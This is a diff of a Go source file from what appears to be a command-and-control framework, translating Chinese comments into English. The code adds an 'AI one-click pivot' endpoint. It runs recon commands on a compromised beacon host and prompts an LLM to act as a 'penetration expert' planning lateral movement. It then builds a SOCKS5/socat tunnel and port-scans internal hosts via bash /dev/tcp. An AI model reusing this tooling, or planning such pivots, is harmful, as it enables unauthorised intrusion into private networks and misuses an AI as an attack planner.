@@ -1,49 +1,49 @@
 package server
 
-// c2_tunnel_ai.go — AI 一键内网穿透：
-//   POST /api/tools/c2/tunnel/auto     一键穿透（AI 驱动全自动）
-//   POST /api/tools/c2/tunnel/stop     一键停止（已有，增强清理）
+// c2_tunnel_ai.go — AI one-click internal network pivoting:
+//   POST /api/tools/c2/tunnel/auto     one-click pivot (fully automatic, AI driven)
+//   POST /api/tools/c2/tunnel/stop     one-click stop (pre-existing, with enhanced cleanup)
 //
-// AI 一键流程：
-//   1) 信息收集：从 beacon 获取内网 IP 段、路由表、ARP 表
-//   2) AI 分析：LLM 判断哪些网段值得穿透、哪些内网服务有价值
-//   3) 自动建立隧道：SOCKS5 + 目标端 socat（自动选端口）
-//   4) 验证连通性：通过隧道探测内网服务
-//   5) 结果汇报：穿透了哪些网段、发现了哪些服务
+// AI one-click flow:
+//   1) Recon: pull the internal IP ranges, routing table and ARP table from the beacon
+//   2) AI analysis: the LLM decides which ranges are worth pivoting into and which internal services matter
+//   3) Automatic tunnel setup: SOCKS5 + target-side socat (port chosen automatically)
+//   4) Connectivity check: probe internal services through the tunnel
+//   5) Reporting: which ranges were pivoted and which services were found
 
 import (
-	"os/exec"
 	"context"
 	"encoding/json"
 	"fmt"
 	"net/http"
+	"os/exec"
 	"strings"
 	"time"
 )
 
-// ---- AI 一键穿透 ----
+// ---- AI one-click pivot ----
 
-// c2TunnelAutoPrompt AI 分析内网信息并规划穿透。
-const c2TunnelAutoPrompt = `你是内网渗透专家。根据目标机的网络信息，规划内网穿透策略。
+// c2TunnelAutoPrompt has the AI analyze the network information and plan the pivot.
+const c2TunnelAutoPrompt = `You are an internal network penetration expert. Based on the target machine's network information, plan an internal pivoting strategy.
 
-输入：目标机的网络接口、路由表、ARP 表信息。
-输出：严格的 JSON 数组，每个元素是一条穿透动作：
+Input: the target machine's network interfaces, routing table and ARP table.
+Output: a strict JSON array where each element is one pivoting action:
 [
-  {"action":"tunnel","reason":"为什么要穿透这个网段"},
-  {"action":"scan","target":"要扫描的内网 IP 或网段","ports":"端口列表","reason":"为什么扫描"},
-  {"action":"probe","target":"IP:端口","reason":"为什么要探测这个服务"}
+  {"action":"tunnel","reason":"why this range is worth pivoting into"},
+  {"action":"scan","target":"internal IP or range to scan","ports":"port list","reason":"why scan it"},
+  {"action":"probe","target":"IP:port","reason":"why probe this service"}
 ]
 
-规则：
-1. 最多 5 条动作（保守执行）
-2. tunnel 动作最多 1 条（建一条 SOCKS 隧道就够）
-3. 优先扫描目标机所在 /24 网段的常见端口（22,80,443,3306,5432,6379,8080,8443）
-4. 如果发现新的存活主机，探测其开放服务
-5. 输出只含 JSON，不要围栏、不要解释
+Rules:
+1. At most 5 actions (act conservatively)
+2. At most 1 tunnel action (one SOCKS tunnel is enough)
+3. Prefer scanning the common ports (22,80,443,3306,5432,6379,8080,8443) on the /24 the target machine sits in
+4. If new live hosts turn up, probe their open services
+5. Output JSON only, no code fences, no explanation
 
-只输出 JSON。`
+Output JSON only.`
 
-// C2TunnelAction AI 规划的穿透动作。
+// C2TunnelAction is a pivoting action planned by the AI.
 type C2TunnelAction struct {
 	Action string `json:"action"` // tunnel / scan / probe
 	Target string `json:"target"`
@@ -51,15 +51,15 @@ type C2TunnelAction struct {
 	Reason string `json:"reason"`
 }
 
-// TunnelAutoResult 一键穿透结果。
+// TunnelAutoResult is the result of one one-click pivot run.
 type TunnelAutoResult struct {
-	Step    string `json:"step"`
-	Detail  string `json:"detail"`
-	Output  string `json:"output"`
-	OK      bool   `json:"ok"`
+	Step   string `json:"step"`
+	Detail string `json:"detail"`
+	Output string `json:"output"`
+	OK     bool   `json:"ok"`
 }
 
-// POST /api/tools/c2/tunnel/auto — AI 一键穿透。
+// POST /api/tools/c2/tunnel/auto — AI one-click pivot.
 func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 	var b struct {
 		SessionID  string `json:"session_id"`
@@ -67,22 +67,22 @@ func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 		InternalIP string `json:"internal_ip"`
 	}
 	if err := json.NewDecoder(r.Body).Decode(&b); err != nil || b.SessionID == "" {
-		writeErr(w, 400, "session_id 必填")
+		writeErr(w, 400, "session_id is required")
 		return
 	}
 
 	results := []TunnelAutoResult{}
 
-	// 第 1 步：信息收集（网络接口+路由+ARP）
+	// Step 1: recon (network interfaces + routes + ARP)
 	networkInfo, err := s.c2ExecAndWait(r, b.SessionID,
 		"ip -4 addr show | grep 'inet ' | grep -v '127.0.0.1'; echo '---'; ip route | head -10; echo '---'; cat /proc/net/arp 2>/dev/null | head -10")
 	if err != nil {
-		writeErr(w, 502, "信息收集失败: "+err.Error())
+		writeErr(w, 502, "recon failed: "+err.Error())
 		return
 	}
-	results = append(results, TunnelAutoResult{Step: "信息收集", Detail: "网络接口/路由/ARP", Output: truncateStr(networkInfo, 500), OK: true})
+	results = append(results, TunnelAutoResult{Step: "Recon", Detail: "Network interfaces/routes/ARP", Output: truncateStr(networkInfo, 500), OK: true})
 
-	// 第 2 步：AI 分析规划
+	// Step 2: AI analysis and planning
 	profileID := s.reviewerProfileID()
 	if profileID == 0 {
 		if p, err := s.m.pg.ActiveProfile(); err == nil && p != nil {
@@ -91,20 +91,20 @@ func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 	}
 	prov, _, ok := s.providerForProfile(profileID)
 	if !ok {
-		writeErr(w, 502, "LLM 不可用")
+		writeErr(w, 502, "LLM unavailable")
 		return
 	}
 	ctx, cancel := context.WithTimeout(context.Background(), 60*time.Second)
 	defer cancel()
-	prompt := fmt.Sprintf("目标主机 %s (%s) 的网络信息：\n%s\n\n请规划内网穿透策略：", b.Hostname, b.InternalIP, truncateStr(networkInfo, 2000))
+	prompt := fmt.Sprintf("Network information for target host %s (%s):\n%s\n\nPlan an internal pivoting strategy:", b.Hostname, b.InternalIP, truncateStr(networkInfo, 2000))
 	aiRaw, err := streamCollectText(ctx, prov, c2TunnelAutoPrompt, prompt, defaultCollectMaxTokens)
 	if err != nil {
-		results = append(results, TunnelAutoResult{Step: "AI 分析", Detail: err.Error(), OK: false})
+		results = append(results, TunnelAutoResult{Step: "AI analysis", Detail: err.Error(), OK: false})
 		writeJSON(w, 200, map[string]any{"data": results})
 		return
 	}
 
-	// 剥代码围栏
+	// strip code fences
 	aiRaw = strings.TrimSpace(aiRaw)
 	if i := strings.Index(aiRaw, "["); i >= 0 {
 		if j := strings.LastIndex(aiRaw, "]"); j > i {
@@ -113,36 +113,36 @@ func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 	}
 	var actions []C2TunnelAction
 	if err := json.Unmarshal([]byte(aiRaw), &actions); err != nil || len(actions) == 0 {
-		results = append(results, TunnelAutoResult{Step: "AI 分析", Detail: "AI 输出解析失败（可能是分析性回答）", Output: truncateStr(aiRaw, 500), OK: false})
+		results = append(results, TunnelAutoResult{Step: "AI analysis", Detail: "failed to parse the AI output (it may be an analytical answer)", Output: truncateStr(aiRaw, 500), OK: false})
 		writeJSON(w, 200, map[string]any{"data": results})
 		return
 	}
-	results = append(results, TunnelAutoResult{Step: "AI 分析", Detail: fmt.Sprintf("规划 %d 条动作", len(actions)), OK: true})
+	results = append(results, TunnelAutoResult{Step: "AI analysis", Detail: fmt.Sprintf("planned %d actions", len(actions)), OK: true})
 
-	// 第 3 步：执行动作
+	// Step 3: execute the actions
 	for _, act := range actions {
 		switch act.Action {
 		case "tunnel":
-			// 建立隧道
+			// establish the tunnel
 			remotePort := 13400 + len(tunnelState.Tunnels)*10
 			if err := s.c2TunnelDeploy(r, b.SessionID, b.Hostname, b.InternalIP, remotePort, nil); err != nil {
-				results = append(results, TunnelAutoResult{Step: "建立隧道", Detail: err.Error(), OK: false})
+				results = append(results, TunnelAutoResult{Step: "Tunnel setup", Detail: err.Error(), OK: false})
 				continue
 			}
 			if !tunnelState.SocksRunning {
 				if err := s.c2SocksStart(11080); err != nil {
-					results = append(results, TunnelAutoResult{Step: "SOCKS5", Detail: fmt.Sprintf("目标 socat :%d 已部署，SOCKS5: %s", remotePort, err.Error()), OK: true})
+					results = append(results, TunnelAutoResult{Step: "SOCKS5", Detail: fmt.Sprintf("target socat :%d deployed, SOCKS5: %s", remotePort, err.Error()), OK: true})
 					continue
 				}
 			}
 			results = append(results, TunnelAutoResult{
-				Step: "建立隧道", OK: true,
-				Detail: fmt.Sprintf("SOCKS5 :%d + 目标 socat :%d 已建立", tunnelState.SocksPort, remotePort),
+				Step: "Tunnel setup", OK: true,
+				Detail: fmt.Sprintf("SOCKS5 :%d + target socat :%d established", tunnelState.SocksPort, remotePort),
 			})
 			s.c2Audit(b.SessionID, b.Hostname, "tunnel_auto", "AI auto tunnel")
 
 		case "scan":
-			// 内网扫描（以目标机为跳板）
+			// internal scan (using the target machine as a jump host)
 			ports := act.Ports
 			if ports == "" {
 				ports = "22,80,443,3306,5432,6379,8080,8443"
@@ -150,18 +150,18 @@ func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 			cmd := fmt.Sprintf(`bash -c 'for p in %s; do (echo >/dev/tcp/%s/$p) 2>/dev/null && echo "OPEN %s:$p"; done; echo SCAN-DONE'`, ports, act.Target, act.Target)
 			out, err := s.c2ExecAndWait(r, b.SessionID, cmd)
 			if err != nil {
-				results = append(results, TunnelAutoResult{Step: "内网扫描 " + act.Target, Detail: err.Error(), OK: false})
+				results = append(results, TunnelAutoResult{Step: "Internal scan " + act.Target, Detail: err.Error(), OK: false})
 				continue
 			}
 			open := strings.Count(out, "OPEN")
 			results = append(results, TunnelAutoResult{
-				Step: "内网扫描 " + act.Target, OK: true,
-				Detail: fmt.Sprintf("发现 %d 个开放端口", open),
+				Step: "Internal scan " + act.Target, OK: true,
+				Detail: fmt.Sprintf("found %d open ports", open),
 				Output: truncateStr(out, 300),
 			})
 
 		case "probe":
-			// 探测服务
+			// probe the service
 			parts := strings.SplitN(act.Target, ":", 2)
 			if len(parts) != 2 {
 				continue
@@ -173,46 +173,46 @@ func (s *Server) c2TunnelAuto(w http.ResponseWriter, r *http.Request) {
 			}
 			alive := strings.Contains(out, "ALIVE")
 			results = append(results, TunnelAutoResult{
-				Step: "探测 " + act.Target, OK: alive,
-				Detail: map[bool]string{true: "服务存活", false: "不可达"}[alive],
+				Step: "Probe " + act.Target, OK: alive,
+				Detail: map[bool]string{true: "Service alive", false: "Unreachable"}[alive],
 			})
 		}
 	}
 
-	// 汇总
+	// summary
 	tunnelState.mu.Lock()
 	tunnelCount := len(tunnelState.Tunnels)
 	socksPort := tunnelState.SocksPort
 	socksRunning := tunnelState.SocksRunning
 	tunnelState.mu.Unlock()
 
-	summary := fmt.Sprintf("完成：SOCKS5 %s（:%d），%d 条隧道。浏览器连 socks5://127.0.0.1:%d 即可穿透内网。",
-		map[bool]string{true: "运行中", false: "未启动"}[socksRunning], socksPort, tunnelCount, socksPort)
+	summary := fmt.Sprintf("Done: SOCKS5 %s (:%d), %d tunnels. Point your browser at socks5://127.0.0.1:%d to pivot into the internal network.",
+		map[bool]string{true: "running", false: "not started"}[socksRunning], socksPort, tunnelCount, socksPort)
 	if socksRunning {
-		results = append(results, TunnelAutoResult{Step: "完成", Detail: summary, OK: true})
+		results = append(results, TunnelAutoResult{Step: "Done", Detail: summary, OK: true})
 	}
 
 	writeJSON(w, 200, map[string]any{"data": results})
 }
 
-// POST /api/tools/c2/tunnel/stop（增强版：清全部 socat/gost + 状态归零）
+// POST /api/tools/c2/tunnel/stop (enhanced: clear all socat/gost + reset state to zero)
 func (s *Server) c2TunnelStopEnhanced(w http.ResponseWriter, r *http.Request) {
-	// 杀目标端 socat
+	// kill the target-side socat
 	for _, t := range tunnelState.Tunnels {
 		if t.Status == "active" {
 			_, _ = s.c2ExecAndWait(r, t.SessionID, fmt.Sprintf("pkill -f 'TCP-LISTEN:%d' 2>/dev/null; echo OK", t.RemotePort))
 			s.c2Audit(t.SessionID, t.Hostname, "tunnel_stop", "")
 		}
 	}
-	// 杀平台端
+	// kill the platform side
 	c2SocksStop()
 	tunnelState.Tunnels = nil
-	// 额外清理残留 socat
+	// extra cleanup of leftover socat
 	_ = execCommand("pkill", "-f", "socat.*TCP-LISTEN:13")
-	writeJSON(w, 200, map[string]any{"ok": true, "message": "隧道已全部停止并清理"})
+	writeJSON(w, 200, map[string]any{"ok": true, "message": "All tunnels stopped and cleaned up"})
 }
 
-// execCommand 简单包装。
+// execCommand is a thin wrapper.
 func execCommand(name string, args ...string) error {
 	cmd := exec.Command(name, args...)
 	return cmd.Run()
